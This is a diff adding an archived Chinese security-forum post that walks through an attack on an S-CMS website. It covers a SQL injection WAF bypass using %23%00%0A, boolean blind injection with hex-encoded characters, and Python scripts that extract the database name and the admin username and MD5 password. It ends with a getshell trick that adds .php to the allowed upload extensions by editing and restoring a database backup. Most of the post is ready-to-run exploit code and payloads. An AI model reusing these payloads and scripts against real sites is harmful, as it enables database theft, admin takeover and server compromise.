@@ -1,0 +1,242 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>【僵尸申请复活】一次前台SQL绕过Waf与后台Getshell</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>【僵尸申请复活】一次前台SQL绕过Waf与后台Getshell</h1>
+
+<div class="meta">
+
+作者：Closer
+
+<br>
+
+发布时间：2021-04-06 08:46:51
+
+<br>
+
+浏览：1718
+
+&nbsp;&nbsp;
+
+评论：8
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">【僵尸申请复活】一次前台SQL绕过Waf与后台Getshell</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2021-04-06 08:46:51</span>
+<span class="meta_comments"><a href="articles-60294.html#comments">8</a></span>
+                        <span class="meta_author"><a href="members-profile-13164.html" title="Closer" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Closer</a></span>
+                        <span class="meta_eyes">1718</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h1>信息收集</h1>
+<p>打开网站<a href="https://www.t00ls.com/" target="_blank">http://xx.xyz:8035/</a>
+</p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2104/2104060851042e020d565ac9ea.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2104/2104060851042e020d565ac9ea.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>可以通过信息收集发现使用s-cms，在网上寻找漏洞，发现前台注入，</p>
+<pre><code>http://xxx.xyz:8035/?type=product&amp;S_id=3&amp;lang=cn</code></pre>
+<p>注入点为S_id，在测试中发现，如果出现union字符和单引号../这样的字符就会触发waf，触发后返回包会返回一段js代码。</p>
+<pre><code>&lt;script&gt;
+var a = "abc";
+var x;
+while ((x = /b/g.exec(a)) != null) {console.log(x)}
+&lt;/script&gt;</code></pre>
+<p>这样会把浏览器客户端卡爆
+经过fuzz，发现%00后面使用任意字符都不会被waf检测，这样就可以构造sql语句，</p>
+<pre><code>http://xxx.xyz:8035/?lang=cn&amp;type=text&amp;S_id=-1 and (%23%00%0A1) and &lt;注入点&gt;
+
+%23是#符号在Mysql中是注释符可以注释一行。
+而%00是把waf探测截断，使后面的字符不会受到waf检测。
+%0A是换行符，在查询语句拼接后传入到Mysql客户端，语句就会变成
+
+"
+select * from xxx where S_id=-1 and(#%00
+1) and &lt;注入点&gt;
+"</code></pre>
+<p>这时再进行注入将不会受到waf影响。经过测试Union联合查询并没有回显点，那么就使用布尔逻辑盲注。</p>
+<h1>前台注入</h1>
+<p>根据s-cms官方使用说明，数据库中表SL_admin中存放账号密码，账户名字段为A_login，密码字段为A_pwd（采用32位MD5存放）。
+尝试构造，发现网站表明和字段名并没有被修改，还是和官方的一样的。</p>
+<p>但是经过payload构造后爆破时发现不能使用单双引号来引用字符，所以使用十六进制来代替。例如：</p>
+<pre><code>and ('s' = 's')</code></pre>
+<p>绕过waf后这样带有引号的不能出现在payload中（尝试了双引号也不行），所以就需要爆破时使用十六进制0x来代替例如：</p>
+<pre><code>S_id=1%20and%20(%23%00%0A1) and(substring((select A_pwd from SL_admin limit 0,1),1,1)=0x38)</code></pre>
+<p>这时便动手写个脚本就可以拿到后台的账号密码</p>
+<h1>后台getshell</h1>
+<p>登录后台后，找了一些功能去尝试，发现有一处安全管理，可以修改上传文件的格式。但是功能被阉割了，不能修改成功。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2104/2104060852cb1dca2f0d8c9ea3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2104/2104060852cb1dca2f0d8c9ea3.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>同样发现一处文件管理，可以管理文件，但不能修改.php后缀的文件。这里尝试绕过也失败了。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2104/21040608538f6a5e8db3e77709.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2104/21040608538f6a5e8db3e77709.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>后面发现了一处网站备份还原的功能，通过备份网站数据，下载到本地后，通过官方手册发现数据库中SL_safe表里面是允许上传文件的后缀。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2104/2104060853649dc7d4e9378c25.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2104/2104060853649dc7d4e9378c25.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2104/210406085360b8a346b9177f24.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2104/210406085360b8a346b9177f24.png" class="size-full visible animated" width="480px"></a></div>
+那么就把刚刚下载的文件中的SL_safe表的Insert语句修改一下，添加一个.php结尾。然后还原刚刚修改好的备份文件，这样可以达到间接getshell。<p></p>
+<h1>脚本</h1>
+<p>获取数据库名：</p>
+<pre><code>def get_dbname_char(url):
+    payloads = 'abcdefghijklmnopqrstuvwxyz0123456789-=()@!_&lt;&gt;'
+    len_temp = '(%23%00%0A1) and length((select database()))={}'
+    temp = '(%23%00%0A1) and (substring((select database()),{},1)={})'
+    s=''
+    dbn_len = 0
+    for i in range(1,21):
+        len_exp = len_temp.format(i)
+        res = requests.get(url+len_exp)
+        if len(res.text) &gt; 480 :
+            dbn_len = i
+            break
+    for i in range(1, dbn_len+1):
+        for j in payloads:
+            exp = temp.format(i, hex(ord(j)))
+            res = requests.get(url + exp)
+            if len(res.text) &gt; 480 :
+                s = s + j
+                break
+    print("数据库名为:",s)
+def main():
+    url = 'http://xxx:8035/?lang=cn&amp;type=text&amp;S_id=1 and '
+    get_dbname_char(url)</code></pre>
+<p>获取后台账号</p>
+<pre><code>def get_user_char(url):
+    payloads = '0123456789abcdefghijklmnopqrstuvwxyz'
+    len_temp = '(%23%00%0A1) and length((select A_login from SL_admin limit 0,1))={}'
+    temp = '(%23%00%0A1) and (substring((select A_login from SL_admin limit 0,1),{},1)={})'
+    s=''
+    usrlen=0
+    for i in range(1,100):
+        len_exp = len_temp.format(i)
+        res = requests.get(url+len_exp)
+        if len(res.text) &gt; 480 :
+            usrlen=i
+            break
+    for i in range(1,usrlen+1):
+        print("获取用户名第{}个字符....".format(i))
+        for j in payloads:
+            exp = temp.format(i,hex(ord(j)))
+            res = requests.get(url+exp)
+            if len(res.text) &gt; 480 :
+                s = s + j
+                break
+    print("用户名为：",s)
+def main():
+    url = 'http://xxx.xyz:8035/?lang=cn&amp;type=text&amp;S_id=1 and '
+    #get_user_char(url)</code></pre>
+<p>获取后台密码：</p>
+<pre><code>
+def get_pwd_char(url):
+    payloads = '0123456789abcdefghijklmnopqrstuvwxyz'
+    temp = '(%23%00%0A1) and (substring((select A_pwd from SL_admin limit 0,1),{},1)={})'
+    s=''
+    for i in range(1,33):
+        print("获取密码第{}个字符...".format(i))
+        for j in payloads:
+            exp = temp.format(i,hex(ord(j)))
+            res = requests.get(url+exp)
+            if len(res.text) &gt; 480 :
+                s = s + j
+                break
+    print("密码md5值：",s)
+def main():
+    url = 'http://xxx.xyz:8035/?lang=cn&amp;type=text&amp;S_id=1 and '
+    get_pwd_char(url)</code></pre></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/31/64_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13164.html"><span>Closer</span></a><span class="posts">7篇文章</span><span class="posts">86篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
